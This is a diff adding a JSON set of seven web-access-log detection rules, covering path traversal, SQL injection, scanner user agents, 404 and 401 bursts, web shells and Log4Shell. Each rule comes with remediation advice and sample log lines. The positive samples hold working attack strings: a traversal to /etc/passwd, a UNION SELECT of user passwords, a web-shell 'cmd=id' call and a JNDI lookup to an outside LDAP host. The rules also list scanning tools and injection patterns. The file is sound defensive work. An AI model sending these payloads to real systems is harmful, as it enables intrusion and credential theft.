@@ -1,0 +1,274 @@
+[
+ {
+  "id": "FAL-WEB-001",
+  "title": "Path traversal attempt",
+  "severity": "medium",
+  "attack": {
+   "id": "T1190",
+   "name": "Exploit Public-Facing Application",
+   "tactic": "Initial Access"
+  },
+  "logsource": [
+   "web"
+  ],
+  "description": "Request path contains ../ sequences or targets well-known system files.",
+  "remediation": "Check the response status; if 200, inspect the application for file-read exposure. Block the source and patch.",
+  "match": {
+   "any": [
+    {
+     "field": "path_decoded",
+     "op": "contains",
+     "value": "../"
+    },
+    {
+     "field": "path_decoded",
+     "op": "contains",
+     "value": "..\\"
+    },
+    {
+     "field": "path_decoded",
+     "op": "icontains_any",
+     "value": [
+      "/etc/passwd",
+      "boot.ini",
+      "win.ini"
+     ]
+    }
+   ]
+  },
+  "tests": {
+   "format": "web",
+   "positive": [
+    "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET /download?file=../../../../etc/passwd HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0\""
+   ],
+   "negative": [
+    "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET /download?file=report.pdf HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0\""
+   ]
+  }
+ },
+ {
+  "id": "FAL-WEB-002",
+  "title": "SQL injection attempt",
+  "severity": "high",
+  "attack": {
+   "id": "T1190",
+   "name": "Exploit Public-Facing Application",
+   "tactic": "Initial Access"
+  },
+  "logsource": [
+   "web"
+  ],
+  "description": "Request contains common SQL injection payload patterns.",
+  "remediation": "Verify queries use parameters, review database logs for the same time, and block the source. WAF rules help but do not replace code fixes.",
+  "match": {
+   "field": "path_decoded",
+   "op": "regex",
+   "value": "(union[\\s+]+(all[\\s+]+)?select|[\\s+]or[\\s+]+1=1|'[\\s+]*or[\\s+]*'1'='1|sleep\\(\\d+\\)|information_schema|benchmark\\()"
+  },
+  "tests": {
+   "format": "web",
+   "positive": [
+    "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET /item?id=1%20UNION%20SELECT%20username,password%20FROM%20users HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0\""
+   ],
+   "negative": [
+    "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET /item?id=15 HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0\""
+   ]
+  }
+ },
+ {
+  "id": "FAL-WEB-003",
+  "title": "Known vulnerability-scanner user agent",
+  "severity": "low",
+  "attack": {
+   "id": "T1595.002",
+   "name": "Vulnerability Scanning",
+   "tactic": "Reconnaissance"
+  },
+  "logsource": [
+   "web"
+  ],
+  "description": "User-Agent matches sqlmap, Nikto, Nmap, Masscan, Gobuster, WPScan, Nuclei and similar tools.",
+  "remediation": "Expected from authorized scans; otherwise block the source and review what it reached.",
+  "match": {
+   "field": "user_agent",
+   "op": "icontains_any",
+   "value": [
+    "sqlmap",
+    "nikto",
+    "nmap",
+    "masscan",
+    "dirbuster",
+    "gobuster",
+    "wpscan",
+    "nuclei",
+    "acunetix",
+    "zgrab"
+   ]
+  },
+  "tests": {
+   "format": "web",
+   "positive": [
+    "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET / HTTP/1.1\" 200 512 \"-\" \"sqlmap/1.7\""
+   ],
+   "negative": [
+    "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET / HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0 (Windows NT 10.0)\""
+   ]
+  }
+ },
+ {
+  "id": "FAL-WEB-004",
+  "title": "Burst of 404s from one address (content discovery)",
+  "severity": "low",
+  "attack": {
+   "id": "T1595.003",
+   "name": "Wordlist Scanning",
+   "tactic": "Reconnaissance"
+  },
+  "logsource": [
+   "web"
+  ],
+  "description": "Fifty or more 404 responses to one source within a minute.",
+  "remediation": "Rate-limit or block the source; check for any 200 responses to sensitive paths from it.",
+  "match": {
+   "field": "status",
+   "op": "eq",
+   "value": "404"
+  },
+  "threshold": {
+   "count": 50,
+   "window_s": 60,
+   "group_by": [
+    "src_ip"
+   ]
+  },
+  "tests": {
+   "format": "web",
+   "positive": [
+    {
+     "line": "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET /admin.php HTTP/1.1\" 404 512 \"-\" \"Mozilla/5.0\"",
+     "repeat": 50
+    }
+   ],
+   "negative": [
+    {
+     "line": "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET /admin.php HTTP/1.1\" 404 512 \"-\" \"Mozilla/5.0\"",
+     "repeat": 5
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WEB-005",
+  "title": "Burst of HTTP 401 responses (credential guessing)",
+  "severity": "medium",
+  "attack": {
+   "id": "T1110",
+   "name": "Brute Force",
+   "tactic": "Credential Access"
+  },
+  "logsource": [
+   "web"
+  ],
+  "description": "Twenty or more 401 responses to one source within five minutes.",
+  "remediation": "Add rate limiting and lockout/MFA to the login endpoint and block the source.",
+  "match": {
+   "field": "status",
+   "op": "eq",
+   "value": "401"
+  },
+  "threshold": {
+   "count": 20,
+   "window_s": 300,
+   "group_by": [
+    "src_ip"
+   ]
+  },
+  "tests": {
+   "format": "web",
+   "positive": [
+    {
+     "line": "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET /login HTTP/1.1\" 401 512 \"-\" \"Mozilla/5.0\"",
+     "repeat": 20
+    }
+   ],
+   "negative": [
+    {
+     "line": "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET /login HTTP/1.1\" 401 512 \"-\" \"Mozilla/5.0\"",
+     "repeat": 3
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WEB-006",
+  "title": "Possible web shell request",
+  "severity": "high",
+  "attack": {
+   "id": "T1505.003",
+   "name": "Web Shell",
+   "tactic": "Persistence"
+  },
+  "logsource": [
+   "web"
+  ],
+  "description": "Script file requested with a cmd=, exec=, command= or shell= parameter.",
+  "remediation": "Search the web root for recently modified script files and unknown uploads; isolate the server if one is found.",
+  "match": {
+   "field": "path_decoded",
+   "op": "regex",
+   "value": "\\.(php|jsp|jspx|asp|aspx)\\?(.*&)?(cmd|exec|command|shell)="
+  },
+  "tests": {
+   "format": "web",
+   "positive": [
+    "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET /uploads/img.php?cmd=id HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0\""
+   ],
+   "negative": [
+    "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET /index.php?page=home HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0\""
+   ]
+  }
+ },
+ {
+  "id": "FAL-WEB-007",
+  "title": "Log4Shell-style JNDI lookup in request",
+  "severity": "critical",
+  "attack": {
+   "id": "T1190",
+   "name": "Exploit Public-Facing Application",
+   "tactic": "Initial Access"
+  },
+  "logsource": [
+   "web"
+  ],
+  "description": "Request path, User-Agent or Referer contains a ${jndi: lookup.",
+  "remediation": "Confirm Log4j is patched or mitigated on every Java service behind this endpoint and check outbound connections from them.",
+  "match": {
+   "any": [
+    {
+     "field": "path_decoded",
+     "op": "icontains",
+     "value": "${jndi:"
+    },
+    {
+     "field": "user_agent",
+     "op": "icontains",
+     "value": "${jndi:"
+    },
+    {
+     "field": "referer",
+     "op": "icontains",
+     "value": "${jndi:"
+    }
+   ]
+  },
+  "tests": {
+   "format": "web",
+   "positive": [
+    "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET / HTTP/1.1\" 200 512 \"-\" \"${jndi:ldap://203.0.113.5/a}\""
+   ],
+   "negative": [
+    "198.51.100.20 - - [20/Nov/2026:10:00:00 +0000] \"GET / HTTP/1.1\" 200 512 \"-\" \"curl/8.0\""
+   ]
+  }
+ }
+]
